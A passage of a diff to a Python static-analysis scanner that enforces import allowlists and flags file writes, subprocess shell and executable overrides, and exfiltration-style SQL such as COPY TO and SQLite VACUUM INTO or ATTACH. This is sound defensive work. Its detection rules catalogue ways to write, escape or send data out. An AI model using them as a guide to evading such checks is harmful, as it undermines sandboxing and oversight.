+                        for item_set in seq:
+                            str_env.setdefault(node.target.id, set()).update(item_set)
+                elif isinstance(node.target, (ast.Tuple, ast.List)) and isinstance(node.iter, (ast.List, ast.Tuple)):
+                    for elt in node.iter.elts:
+                        if isinstance(elt, (ast.Tuple, ast.List)) and len(elt.elts) == len(node.target.elts):
+                            for te, ve in zip(node.target.elts, elt.elts):
+                                _bind_target(te, ve)
             elif isinstance(node, ast.Match):
                 # Propagate match subject to ast.MatchAs patterns (`match x: case y:`)
                 for case in node.cases:
@@ -2904,6 +3246,57 @@ def _is_read_only_mode(mode_node: ast.AST | None, str_env: dict[str, set[str]]) 
     )
 
 
+def _has_star_args_or_kwargs(call: ast.Call) -> bool:
+    """Return True if a call unpacks *args or **kwargs (fail closed on security boundaries)."""
+    return any(isinstance(a, ast.Starred) for a in call.args) or any(
+        kw.arg is None for kw in call.keywords
+    )
+
+
+_ALLOWED_OS_OPEN_READONLY_FLAGS: frozenset[str] = frozenset({
+    "O_RDONLY", "O_NONBLOCK", "O_CLOEXEC", "O_NOFOLLOW", "O_DIRECTORY",
+})
+
+
+def _is_strict_readonly_os_open_flags(flags_node: ast.AST | None) -> bool:
+    """Return True ONLY when `os.open` flags AST is strictly bitwise-OR of read-only flags with O_RDONLY."""
+    if flags_node is None:
+        return False
+    saw_rdonly = False
+
+    def _ok(node: ast.AST) -> bool:
+        nonlocal saw_rdonly
+        if isinstance(node, ast.BinOp) and isinstance(node.op, ast.BitOr):
+            return _ok(node.left) and _ok(node.right)
+        if (
+            isinstance(node, ast.Attribute)
+            and isinstance(node.value, ast.Name)
+            and node.value.id == "os"
+            and node.attr in _ALLOWED_OS_OPEN_READONLY_FLAGS
+        ):
+            if node.attr == "O_RDONLY":
+                saw_rdonly = True
+            return True
+        # Exact audited `getattr(os, "O_NONBLOCK", 0)` in packages/spine/store/anchor.py
+        if (
+            isinstance(node, ast.Call)
+            and isinstance(node.func, ast.Name)
+            and node.func.id == "getattr"
+            and not node.keywords
+            and len(node.args) == 3
+            and isinstance(node.args[0], ast.Name)
+            and node.args[0].id == "os"
+            and isinstance(node.args[1], ast.Constant)
+            and node.args[1].value == "O_NONBLOCK"
+            and isinstance(node.args[2], ast.Constant)
+            and node.args[2].value == 0
+        ):
+            return True
+        return False
+
+    return _ok(flags_node) and saw_rdonly
+
+
 def _classify_file_write_call(
     call: ast.Call,
     str_env: dict[str, set[str]],
@@ -2956,6 +3349,11 @@ def _classify_file_write_call(
 
     # 1. open(...) / io.open(...) / codecs.open(...) (direct or aliased `w = open`)
     if resolved in ("open", "builtins.open", "io.open", "codecs.open"):
+        path_arg = call.args[0] if (call.args and not isinstance(call.args[0], ast.Starred)) else next(
+            (kw.value for kw in call.keywords if kw.arg == "file"), None
+        )
+        if _has_star_args_or_kwargs(call):
+            return True, path_arg, f"{resolved}(*args/**kwargs)"
         mode_node = None
         if len(call.args) >= 2:
             mode_node = call.args[1]
@@ -2963,9 +3361,6 @@ def _classify_file_write_call(
             if kw.arg == "mode":
                 mode_node = kw.value
         if not _is_read_only_mode(mode_node, str_env):
-            path_arg = call.args[0] if call.args else next(
-                (kw.value for kw in call.keywords if kw.arg == "file"), None
-            )
             return True, path_arg, resolved
         return False, None, ""
 
@@ -2973,13 +3368,15 @@ def _classify_file_write_call(
     if resolved in (
         "Path.open", "pathlib.Path.open", "PosixPath.open", "WindowsPath.open",
     ):
+        path_arg = call.args[0] if (call.args and not isinstance(call.args[0], ast.Starred)) else None
+        if _has_star_args_or_kwargs(call):
+            return True, path_arg, f"unbound {resolved}(*args/**kwargs)"
         # Unbound: arg 0 is self (the Path!), arg 1 is mode!
         mode_node = call.args[1] if len(call.args) >= 2 else None
         for kw in call.keywords:
             if kw.arg == "mode":
                 mode_node = kw.value
         if not _is_read_only_mode(mode_node, str_env):
-            path_arg = call.args[0] if call.args else None
             return True, path_arg, f"unbound {resolved}"
         return False, None, ""
 
@@ -2993,20 +3390,41 @@ def _classify_file_write_call(
             and fn.value.id == "_OPENER"
         ):
             return False, None, ""
+        path_arg = fn.value if isinstance(fn, ast.Attribute) else None
+        if _has_star_args_or_kwargs(call):
+            return True, path_arg, f"{resolved}(*args/**kwargs)"
         mode_node = call.args[0] if len(call.args) >= 1 else None
         for kw in call.keywords:
             if kw.arg == "mode":
                 mode_node = kw.value
         if not _is_read_only_mode(mode_node, str_env):
-            path_arg = fn.value if isinstance(fn, ast.Attribute) else None
             return True, path_arg, resolved
         return False, None, ""
 
-    # 3. Path.write_text / Path.write_bytes (bound, unbound, or aliased `wt = Path(...).write_text`)
+    # 3. Path.write_text / Path.write_bytes / Path.{rename,replace,copy,move,hardlink_to,symlink_to,touch}
     if (
         resolved.endswith(".write_text")
         or resolved.endswith(".write_bytes")
         or resolved in ("write_text", "write_bytes")
+    ):
+        path_arg = (
+            fn.value if (isinstance(fn, ast.Attribute) and is_bound_method)
+            else (call.args[0] if call.args else None)
+        )
+        return True, path_arg, resolved
+    if (
+        resolved.endswith((".rename", ".hardlink_to", ".symlink_to", ".touch"))
+        or resolved in (
+            "Path.replace", "pathlib.Path.replace", "PosixPath.replace", "WindowsPath.replace",
+            "Path.rename", "pathlib.Path.rename", "Path.copy", "pathlib.Path.copy",
+            "Path.move", "pathlib.Path.move", "Path.hardlink_to", "Path.symlink_to", "Path.touch",
+        )
+        or (
+            resolved.endswith(".replace")
+            and is_bound_method
+            and len(call.args) == 1
+            and not call.keywords
+        )
     ):
         path_arg = (
             fn.value if (isinstance(fn, ast.Attribute) and is_bound_method)
@@ -3019,10 +3437,21 @@ def _classify_file_write_call(
         path_arg = call.args[0] if call.args else None
         return True, path_arg, "write_export"
 
-    # 5. os.write / os.fdopen (non-readonly) / os.open (with write flags) — handles `o = os`!
-    if resolved in ("os.write", "posix.write"):
+    # 5. os.write / pwrite / writev / pwritev / sendfile / copy_file_range / truncate / fdopen / open
+    if resolved in (
+        "os.write", "posix.write",
+        "os.pwrite", "posix.pwrite",
+        "os.writev", "posix.writev",
+        "os.pwritev", "posix.pwritev",
+        "os.sendfile", "posix.sendfile",
+        "os.copy_file_range", "posix.copy_file_range",
+        "os.truncate", "posix.truncate",
+        "os.ftruncate", "posix.ftruncate",
+    ):
         return True, None, resolved
     if resolved in ("os.fdopen", "posix.fdopen"):
+        if _has_star_args_or_kwargs(call):
+            return True, None, f"{resolved}(*args/**kwargs)"
         mode_node = call.args[1] if len(call.args) >= 2 else None
         for kw in call.keywords:
             if kw.arg == "mode":
@@ -3031,19 +3460,22 @@ def _classify_file_write_call(
             return True, None, resolved
         return False, None, ""
     if resolved in ("os.open", "posix.open"):
-        flags_node = call.args[1] if len(call.args) >= 2 else None
+        path_arg = call.args[0] if (call.args and not isinstance(call.args[0], ast.Starred)) else None
+        if _has_star_args_or_kwargs(call):
+            return True, path_arg, f"{resolved}(*args/**kwargs)"
+        flags_node = call.args[1] if len(call.args) >= 2 else next(
+            (kw.value for kw in call.keywords if kw.arg == "flags"), None
+        )
         if isinstance(flags_node, ast.Name) and expr_env and flags_node.id in expr_env:
             flags_node = expr_env[flags_node.id]
-        flags_src = ast.unparse(flags_node) if flags_node is not None else ""
-        if any(tok in flags_src for tok in ("O_WRONLY", "O_RDWR", "O_CREAT", "O_APPEND", "O_TRUNC")):
-            return True, (call.args[0] if call.args else None), resolved
-        # Non-literal/unknown flags fail closed if O_RDONLY isn't the sole access mode
-        if "O_RDONLY" not in flags_src:
-            return True, (call.args[0] if call.args else None), resolved
+        if not _is_strict_readonly_os_open_flags(flags_node):
+            return True, path_arg, resolved
         return False, None, ""
 
-    # 6. tempfile.NamedTemporaryFile (fail closed unless literal delete=True and zero dir=!) / mkstemp
+    # 6. tempfile.NamedTemporaryFile (fail closed on *args/**kwargs, dir=, or non-True delete=) / mkstemp
     if resolved in ("tempfile.NamedTemporaryFile", "NamedTemporaryFile"):
+        if _has_star_args_or_kwargs(call):
+            return True, None, "NamedTemporaryFile(*args/**kwargs)"
         has_dir = any(kw.arg == "dir" for kw in call.keywords) or len(call.args) >= 6
         delete_kw = next((kw.value for kw in call.keywords if kw.arg == "delete"), None)
         delete_ok = delete_kw is None or (
@@ -3055,12 +3487,14 @@ def _classify_file_write_call(
     if resolved in ("tempfile.mkstemp", "mkstemp"):
         return True, None, resolved
 
-    # 7. Additional persistence sinks: sqlite3.connect / sqlite3.Connection (unless ":memory:"),
+    # 7. Additional persistence sinks: sqlite3.connect / sqlite3.Connection,
     #    logging.*FileHandler, shutil.copy*/move/make_archive, os.rename/replace/link/symlink/mknod
     if resolved in ("sqlite3.connect", "sqlite3.Connection"):
-        db_arg = call.args[0] if call.args else next(
+        db_arg = call.args[0] if (call.args and not isinstance(call.args[0], ast.Starred)) else next(
             (kw.value for kw in call.keywords if kw.arg == "database"), None
         )
+        if _has_star_args_or_kwargs(call) or rel_posix not in ALLOWED_SQLITE3_IMPORTERS:
+            return True, db_arg, resolved
         db_vals, db_dyn = _resolve_str_values(db_arg, str_env) if db_arg is not None else (set(), True)
         if db_dyn or db_vals != {":memory:"}:
             return True, db_arg, resolved
@@ -3096,27 +3530,33 @@ def _all_bound_names_in_node(node: ast.AST) -> set[str]:
     return names
 
 
+def _all_binding_counts(node: ast.AST) -> dict[str, int]:
+    """Single-pass count of EVERY binding/shadowing site for all names in `node`."""
+    counts: dict[str, int] = {}
+    for n in ast.walk(node):
+        nm: str | None = None
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store):
+            nm = n.id
+        elif isinstance(n, ast.arg):
+            nm = n.arg
+        elif isinstance(n, (ast.MatchAs, ast.MatchStar)) and n.name:
+            nm = n.name
+        elif isinstance(n, ast.MatchMapping) and n.rest:
+            nm = n.rest
+        elif isinstance(n, ast.ExceptHandler) and n.name:
+            nm = n.name
+        elif isinstance(n, (ast.FunctionDef, ast.AsyncFunctionDef, ast.ClassDef)):
+            nm = n.name
+        elif isinstance(n, ast.alias):
+            nm = n.asname or n.name.split(".")[0]
+        if nm is not None:
+            counts[nm] = counts.get(nm, 0) + 1
+    return counts
+
+
 def _count_name_bindings(node: ast.AST, name: str) -> int:
     """Count EVERY binding/shadowing site for `name` (Store, arg, Match*, ExceptHandler, def/class/alias)."""
-    count = 0
-    for n in ast.walk(node):
-        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == name:
-            count += 1
-        elif isinstance(n, ast.arg) and n.arg == name:
-            count += 1
-        elif isinstance(n, ast.MatchAs) and n.name == name:
-            count += 1
-        elif isinstance(n, ast.MatchStar) and n.name == name:
-            count += 1
-        elif isinstance(n, ast.MatchMapping) and n.rest == name:
-            count += 1
-        elif isinstance(n, ast.ExceptHandler) and n.name == name:
-            count += 1
-        elif isinstance(n, (ast.FunctionDef, ast.AsyncFunctionDef, ast.ClassDef)) and n.name == name:
-            count += 1
-        elif isinstance(n, ast.alias) and (n.asname or n.name.split(".")[0]) == name:
-            count += 1
-    return count
+    return _all_binding_counts(node).get(name, 0)
 
 
 def _is_audited_ephemeral_tempdir_write(
@@ -3144,6 +3584,10 @@ def _is_audited_ephemeral_tempdir_write(
         return False
     target_var = path_arg.id
 
+    # Require `tempfile` to never be shadowed inside `func_node` (P0-3 B3.7)!
+    if _count_name_bindings(func_node, "tempfile") != 0:
+        return False
+
     # Walk parent `ast.With` blocks inside func_node that contain `write_call`.
     for node in ast.walk(func_node):
         if not isinstance(node, ast.With):
@@ -3154,15 +3598,10 @@ def _is_audited_ephemeral_tempdir_write(
             ctx = item.context_expr
             if not (
                 isinstance(ctx, ast.Call)
-                and (
-                    (
-                        isinstance(ctx.func, ast.Attribute)
-                        and isinstance(ctx.func.value, ast.Name)
-                        and ctx.func.value.id == "tempfile"
-                        and ctx.func.attr == "TemporaryDirectory"
-                    )
-                    or (isinstance(ctx.func, ast.Name) and ctx.func.id == "TemporaryDirectory")
-                )
+                and isinstance(ctx.func, ast.Attribute)
+                and isinstance(ctx.func.value, ast.Name)
+                and ctx.func.value.id == "tempfile"
+                and ctx.func.attr == "TemporaryDirectory"
             ):
                 continue
             # STRICT: zero positional args AND zero keyword args (blocks dir=... and delete=False!).
@@ -3178,6 +3617,9 @@ def _is_audited_ephemeral_tempdir_write(
                 continue
 
             def _is_safe_temp_join(var_name: str, *, require_before_lineno: int | None = None) -> bool:
+                # Exhaustive binding check (catches AugAssign, MatchAs, For, With, ExceptHandler, etc. — P0-3 B3.6!)
+                if _count_name_bindings(body_mod, var_name) != 1:
+                    return False
                 bindings: list[tuple[int, ast.AST, bool]] = []
                 top_body_ids = {id(st) for st in node.body}
                 for sub in ast.walk(body_mod):
@@ -3188,6 +3630,8 @@ def _is_audited_ephemeral_tempdir_write(
                             elif isinstance(t, (ast.Tuple, ast.List)):
                                 if var_name in _all_bound_names_in_node(t):
                                     return False
+                    elif isinstance(sub, ast.AugAssign) and isinstance(sub.target, ast.Name) and sub.target.id == var_name:
+                        return False
                     elif isinstance(sub, ast.AnnAssign) and isinstance(sub.target, ast.Name) and sub.target.id == var_name:
                         return False
                     elif isinstance(sub, ast.NamedExpr) and isinstance(sub.target, ast.Name) and sub.target.id == var_name:
@@ -3197,6 +3641,8 @@ def _is_audited_ephemeral_tempdir_write(
                     elif isinstance(sub, ast.MatchStar) and sub.name == var_name:
                         return False
                     elif isinstance(sub, ast.MatchMapping) and sub.rest == var_name:
+                        return False
+                    elif isinstance(sub, ast.ExceptHandler) and sub.name == var_name:
                         return False
                     elif isinstance(sub, ast.For) and var_name in _all_bound_names_in_node(sub.target):
                         return False
@@ -3375,10 +3821,34 @@ def scan_python_source(
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: unallowlisted socket import"
                     )
-                if (mod == "http.client" or mod.startswith("http.client.")) and rel_posix not in ALLOWED_HTTP_CLIENT_IMPORTERS:
+                if top == "http":
+                    if rel_posix not in ALLOWED_HTTP_CLIENT_IMPORTERS:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted http import {mod!r} (only `from http import HTTPStatus` permitted)"
+                        )
+                    elif mod != "http.client" or alias.asname is not None:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted http submodule/alias import {mod!r}"
+                        )
+                if top == "logging":
+                    if mod != "logging" or alias.asname is not None:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden logging submodule/alias import {mod!r}"
+                        )
+                if top == "inspect":
+                    if rel_posix not in ALLOWED_INSPECT_IMPORTERS or mod != "inspect" or alias.asname is not None:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted inspect import {mod!r}"
+                        )
+                if top == "starlette":
                     findings.append(
-                        f"{rel_posix}:L{node.lineno}: unallowlisted http.client import"
+                        f"{rel_posix}:L{node.lineno}: forbidden whole-module starlette import {mod!r}"
                     )
+                if top == "sqlite3":
+                    if rel_posix not in ALLOWED_SQLITE3_IMPORTERS or mod != "sqlite3" or alias.asname is not None:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted sqlite3 import {mod!r}"
+                        )
                 if (mod == "urllib.request" or mod.startswith("urllib.request.")):
                     if rel_posix not in ALLOWED_URLLIB_REQUEST_IMPORTERS or rel_posix == "packages/spine/api/app.py":
                         findings.append(
@@ -3413,6 +3883,10 @@ def scan_python_source(
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden whole-module import of {mod!r}"
                     )
+                if mod == "packages.spine.understand.router" or mod.startswith("packages.spine.understand.router."):
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: forbidden whole-module import of {mod!r}"
+                    )
                 if mod == "packages.spine.notify.wire_transport" and rel_posix not in ALLOWED_WIRE_TRANSPORT_IMPORTERS:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: unallowlisted wire_transport import"
@@ -3435,9 +3909,18 @@ def scan_python_source(
             top = mod.split(".")[0] if mod else ""
             names = [a.name for a in node.names]
             for a in node.names:
+                if a.name == "*":
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: wildcard star-import `from {mod} import *` forbidden"
+                    )
                 if a.name == "PROVIDERS" and a.asname is not None:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: aliased import of PROVIDERS (`as {a.asname}`) forbidden"
+                    )
+                # P0-1: Ban ALL transitive re-export imports of privileged/egress symbols outside exact owning modules!
+                if a.name in FORBIDDEN_REEXPORT_SYMBOLS and (mod, a.name) not in ALLOWED_OWNING_REEXPORT_SOURCES:
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: forbidden transitive re-export import `from {mod} import {a.name}`"
                     )
             if top and top not in allowed_top:
                 findings.append(
@@ -3453,9 +3936,36 @@ def scan_python_source(
                             )
             if top == "socket" and rel_posix not in ALLOWED_SOCKET_IMPORTERS:
                 findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted socket import")
-            if (mod == "http.client" or (mod == "http" and "client" in names)):
-                if rel_posix not in ALLOWED_HTTP_CLIENT_IMPORTERS or rel_posix == "evals/tranche/adversarial_eval.py":
-                    findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted http.client from-import")
+            if top == "http":
+                if not (
+                    mod == "http"
+                    and names == ["HTTPStatus"]
+                    and all(a.asname is None for a in node.names)
+                ):
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: unallowlisted http from-import `from {mod} import {names}`"
+                    )
+            if top == "logging":
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden logging from-import `from {mod} import {names}` (use bare `import logging`)"
+                )
+            if top == "inspect":
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden inspect from-import `from {mod} import {names}`"
+                )
+            if top == "starlette":
+                allowed_st = ALLOWED_STARLETTE_IMPORTS.get(rel_posix, frozenset())
+                for a in node.names:
+                    if (mod, a.name) not in allowed_st or (
+                        a.asname is not None and not (a.name == "HTTPException" and a.asname == "StarletteHTTPException")
+                    ):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted starlette import `from {mod} import {a.name}`"
+                        )
+            if top == "sqlite3":
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden sqlite3 from-import `from {mod} import {names}`"
+                )
             if (mod == "urllib.request" or (mod == "urllib" and "request" in names)):
                 if rel_posix not in ALLOWED_URLLIB_REQUEST_IMPORTERS:
                     findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted urllib.request import")
@@ -3528,6 +4038,24 @@ def scan_python_source(
                                 f"{rel_posix}:L{node.lineno}: unallowlisted understand.provider symbol {nm!r}"
                             )
 
+            # Gate understand.router (P0-1: closed importer allowlist for build_call & router!)
+            if mod == "packages.spine.understand.router":
+                allowed_rsyms = ALLOWED_UNDERSTAND_ROUTER_IMPORTERS.get(rel_posix, frozenset())
+                for nm in names:
+                    if nm == "*" or nm not in allowed_rsyms:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted understand.router symbol {nm!r}"
+                        )
+            elif mod == "packages.spine.understand" and "router" in names:
+                if rel_posix not in ALLOWED_EVAL_ROUTER_MODULE_IMPORTERS:
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: forbidden module import `from packages.spine.understand import router`"
+                    )
+                else:
+                    for a in node.names:
+                        if a.name == "router":
+                            module_alias_names.add(a.asname or a.name)
+
             if (
                 mod == "packages.spine.notify.wire_transport"
                 or (mod == "packages.spine.notify" and "wire_transport" in names)
@@ -3583,6 +4111,9 @@ def scan_python_source(
             stmts, parent_str_env, parent_seq_env, parent_alias_env
         )
         # Track single-assignment local expressions in this scope only (e.g., `flags = os.O_RDONLY | ...`)
+        # AND evict ANY name with >1 total bindings (including for/with/MatchAs/AugAssign — closes B4.11!).
+        scope_mod = ast.Module(body=stmts, type_ignores=[])
+        scope_bind_counts = _all_binding_counts(scope_mod)
         expr_env: dict[str, ast.AST] = {}
         expr_counts: dict[str, int] = {}
         _expr_stack: list[ast.AST] = list(stmts)
@@ -3596,7 +4127,7 @@ def scan_python_source(
             if not isinstance(s_node, (ast.FunctionDef, ast.AsyncFunctionDef)):
                 _expr_stack.extend(ast.iter_child_nodes(s_node))
         for k, cnt in expr_counts.items():
-            if cnt > 1:
+            if cnt > 1 or scope_bind_counts.get(k, 0) != 1:
                 expr_env.pop(k, None)
 
         local_mod_aliases = set(scope_mod_aliases)
@@ -3644,6 +4175,10 @@ def scan_python_source(
                 elif tree_kind == "packages" and node.id == "open" and id(node) not in direct_call_func_ids:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of open"
+                    )
+                elif node.id == "build_call" and id(node) not in direct_call_func_ids:
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of build_call"
                     )
 
             # 0b. Exhaustive read-only invariant on PROVIDERS / *.PROVIDERS (blocks dict.update(PROVIDERS, ...),
@@ -3711,17 +4246,21 @@ def scan_python_source(
                 (isinstance(node, ast.Constant) and isinstance(node.value, (str, bytes, bytearray)))
                 or isinstance(node, ast.JoinedStr)
                 or (_AST_TEMPLATE_STR is not None and isinstance(node, _AST_TEMPLATE_STR))
-                or (isinstance(node, ast.Subscript) and isinstance(node.slice, ast.Slice))
+                or isinstance(node, ast.Subscript)
                 or (isinstance(node, ast.BinOp) and isinstance(node.op, (ast.Add, ast.Mod)))
                 or (isinstance(node, ast.Call) and _is_str_resolvable_call(node))
             ):
-                vals, _ = _resolve_str_values(node, str_env)
+                vals, _ = _resolve_str_values(node, str_env, seq_env=seq_env)
                 for s in vals:
                     for tm in _PERSON_TABLE_RE.finditer(s):
                         person_tables_referenced.add(tm.group(0).lower())
                     if tree_kind == "packages" and _SQL_COPY_TO_RE.search(s):
                         findings.append(
                             f"{rel_posix}:L{getattr(node, 'lineno', 0)}: forbidden SQL COPY ... TO statement"
+                        )
+                    if tree_kind == "packages" and _SQL_SQLITE_EXFIL_RE.search(s):
+                        findings.append(
+                            f"{rel_posix}:L{getattr(node, 'lineno', 0)}: forbidden SQLite VACUUM INTO / ATTACH statement"
                         )
                     if _FORBIDDEN_TRAINING_PATH_RE.search(s) and "/" in s and " " not in s.strip():
                         findings.append(
@@ -3737,10 +4276,10 @@ def scan_python_source(
                 for k_node, v_node in zip(node.keys, node.values):
                     if k_node is None:
                         continue
-                    kvals, _ = _resolve_str_values(k_node, str_env)
+                    kvals, _ = _resolve_str_values(k_node, str_env, seq_env=seq_env)
                     _check_training_key_value(rel_posix, node.lineno, kvals, v_node, findings)
             elif isinstance(node, ast.DictComp):
-                kvals, _ = _resolve_str_values(node.key, str_env)
+                kvals, _ = _resolve_str_values(node.key, str_env, seq_env=seq_env)
                 # Also resolve comprehension generator iterable if it's a literal/var sequence!
                 for gen in node.generators:
                     seq = _resolve_seq_of_strings(gen.iter, str_env, seq_env)
@@ -3753,7 +4292,7 @@ def scan_python_source(
             if isinstance(node, ast.Assign):
                 for tgt in node.targets:
                     if isinstance(tgt, ast.Subscript):
-                        kvals, _ = _resolve_str_values(tgt.slice, str_env)
+                        kvals, _ = _resolve_str_values(tgt.slice, str_env, seq_env=seq_env)
                         _check_training_key_value(rel_posix, node.lineno, kvals, node.value, findings)
 
             # 4b. Forbidden reflection dunder attribute access, os exec, gated submodule traversal & sys.modules
@@ -3798,6 +4337,38 @@ def scan_python_source(
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden sys.modules access"
                     )
+                # Narrow `logging.<attr>` & `inspect.<attr>` allowlists (P0-2):
+                if isinstance(node.value, ast.Name):
+                    vbase = alias_env.get(node.value.id, node.value.id)
+                    if vbase == "logging" and node.attr not in ALLOWED_LOGGING_ATTRS:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden logging attribute logging.{node.attr}"
+                        )
+                    if vbase == "inspect" and (
+                        rel_posix not in ALLOWED_INSPECT_IMPORTERS
+                        or node.attr not in ALLOWED_INSPECT_ATTRS
+                    ):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden inspect attribute inspect.{node.attr}"
+                        )
+                    # Forbid transitive re-export attribute access on any module alias (e.g. `session.oidc`, `router.make_openai_compat_call`)
+                    if (
+                        node.value.id in local_mod_aliases
+                        and node.attr in FORBIDDEN_REEXPORT_SYMBOLS
+                        and not (
+                            node.attr == "build_call"
+                            and rel_posix == "evals/tranche/adversarial_eval.py"
+                            and node.value.id == "router"
+                        )
+                        and not (
+                            node.attr == "socket"
+                            and node.value.id == "socket"
+                            and rel_posix in ALLOWED_SOCKET_IMPORTERS
+                        )
+                    ):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden transitive module attribute {node.value.id}.{node.attr}"
+                        )
                 # Narrow-allowlist `evals/tranche/adversarial_eval.py`: ONLY `http.client.HTTPException`
                 if (
                     rel_posix == "evals/tranche/adversarial_eval.py"
@@ -3874,6 +4445,38 @@ def scan_python_source(
                         f"{rel_posix}:L{node.lineno}: forbidden mutating call PROVIDERS.{fn.attr}()"
                     )
 
+                # Audit `logging.basicConfig(...)` (P0-2 B2.3): forbid filename=, handlers=, stream=, positional or **kwargs!
+                if (
+                    isinstance(fn, ast.Attribute)
+                    and isinstance(fn.value, ast.Name)
+                    and alias_env.get(fn.value.id, fn.value.id) == "logging"
+                    and fn.attr == "basicConfig"
+                ):
+                    if node.args or _has_star_args_or_kwargs(node):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: logging.basicConfig() forbids positional/*args/**kwargs"
+                        )
+                    for kw in node.keywords:
+                        if kw.arg is not None and kw.arg not in ("level", "format"):
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: forbidden logging.basicConfig({kw.arg}=...)"
+                            )
+
+                # Gate `build_call(...)` to exact audited callers (P0-1):
+                if (
+                    (isinstance(fn, ast.Name) and alias_env.get(fn.id, fn.id) in ("build_call", "packages.spine.understand.router.build_call"))
+                    or (isinstance(fn, ast.Attribute) and fn.attr == "build_call")
+                ):
+                    fn_nm = func_node.name if func_node else "<module>"
+                    if (rel_posix, fn_nm) not in (
+                        ("packages/spine/worker.py", "assemble_understanding"),
+                        ("evals/tranche/probe_dag.py", "main"),
+                        ("evals/tranche/adversarial_eval.py", "_ensure_callable"),
+                    ):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted build_call() invocation in {fn_nm}()"
+                        )
+
                 # Audit ALL subprocess.* exec calls across ALL 7 allowlisted importers (plus aliases!)
                 if isinstance(fn, ast.Attribute) and isinstance(fn.value, ast.Name):
                     sub_base = alias_env.get(fn.value.id, fn.value.id)
@@ -3881,11 +4484,19 @@ def scan_python_source(
                         "run", "Popen", "call", "check_call", "check_output",
                         "getoutput", "getstatusoutput",
                     ):
-                        # Unconditionally forbid shell=True (or non-literal shell=...) everywhere
+                        # Unconditionally forbid *args/**kwargs, shell=True/dynamic, executable=, preexec_fn= (P0-3/P0-4 B4.10)!
+                        if _has_star_args_or_kwargs(node):
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: forbidden *args/**kwargs in subprocess.{fn.attr}()"
+                            )
                         for kw in node.keywords:
                             if kw.arg == "shell" and not (isinstance(kw.value, ast.Constant) and kw.value.value is False):
                                 findings.append(
                                     f"{rel_posix}:L{node.lineno}: forbidden shell=True/dynamic in subprocess.{fn.attr}()"
+                                )
+                            elif kw.arg in ("executable", "preexec_fn"):
+                                findings.append(
+                                    f"{rel_posix}:L{node.lineno}: forbidden {kw.arg}= override in subprocess.{fn.attr}()"
                                 )
                         cmd_arg = node.args[0] if node.args else next(
                             (kw.value for kw in node.keywords if kw.arg == "args"), None
@@ -4142,7 +4753,12 @@ def scan_python_source(
                 continue
             # Audited exception 2: zero-arg `with tempfile.TemporaryDirectory() as d:`
             # in audited functions of `worker.py`, `store/anchor.py`, `proof/verify.py`!
-            if _is_audited_ephemeral_tempdir_write(rel_posix, enclosing_func, write_call, path_arg):
+            # Also require module-level `tempfile` not to be shadowed!
+            if (
+                mod_alias_env.get("tempfile") == "tempfile"
+                and _count_name_bindings(tree, "tempfile") == 1
+                and _is_audited_ephemeral_tempdir_write(rel_posix, enclosing_func, write_call, path_arg)
+            ):
                 continue
             tbl_note = (
                 f" (person-data tables {sorted(person_tables_referenced)})"
@@ -4229,8 +4845,13 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
             if node not in reachable_nodes:
                 findings.append(f"{rel_posix}:L{node.lineno}: urllib referenced outside _reachable()")
 
-    # Exhaustively audit EVERY reference to `subprocess` anywhere in canary62.py (catches Popen, aliasing, etc.)
+    # Exhaustively audit EVERY reference to `subprocess` anywhere in canary62.py (catches Popen, aliasing, BASH_ENV, etc.)
+    main_fn = next(
+        (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == "main"),
+        None,
+    )
     subprocess_call_value_ids: set[int] = set()
+    allowed_env_load_ids: set[int] = set()
     for node in ast.walk(tree):
         if (
             isinstance(node, ast.Call)
@@ -4241,7 +4862,8 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
             subprocess_call_value_ids.add(id(node.func.value))
             if not (
                 node.func.attr == "run"
-                and node.args
+                and len(node.args) == 1
+                and not _has_star_args_or_kwargs(node)
                 and isinstance(node.args[0], ast.List)
                 and len(node.args[0].elts) == 2
                 and isinstance(node.args[0].elts[0], ast.Constant)
@@ -4250,6 +4872,41 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
             ):
                 findings.append(
                     f"{rel_posix}:L{node.lineno}: unallowlisted subprocess.{node.func.attr}() in canary62.py"
+                )
+            for kw in node.keywords:
+                if kw.arg not in ("capture_output", "text", "env"):
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: unallowlisted subprocess.run kwarg {kw.arg!r} in canary62.py"
+                    )
+                elif kw.arg == "env":
+                    if isinstance(kw.value, ast.Name) and kw.value.id == "env":
